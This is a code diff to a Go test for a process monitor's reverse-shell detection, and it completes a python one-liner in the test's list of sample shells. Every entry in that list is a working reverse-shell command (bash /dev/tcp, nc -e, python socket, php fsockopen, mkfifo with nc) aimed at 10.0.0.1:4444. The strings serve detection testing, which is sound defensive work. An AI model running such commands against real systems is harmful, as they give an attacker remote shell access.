@@ -214,7 +214,7 @@ func TestProcessMonitor_IsReverseShell(t *testing.T) {
 	shells := []string{
 		"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
 		"nc -e /bin/sh 10.0.0.1 4444",
-		"python -c 'import socket,subprocess,os;s=socket.socket()",
+		`python -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.1",4444));subprocess.call(["/bin/sh","-i"])'`,
 		"php -r '$sock=fsockopen(\"10.0.0.1\",4444)'",
 		"mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 10.0.0.1 4444 > /tmp/f",
 		"openssl s_client -connect 10.0.0.1:4444",
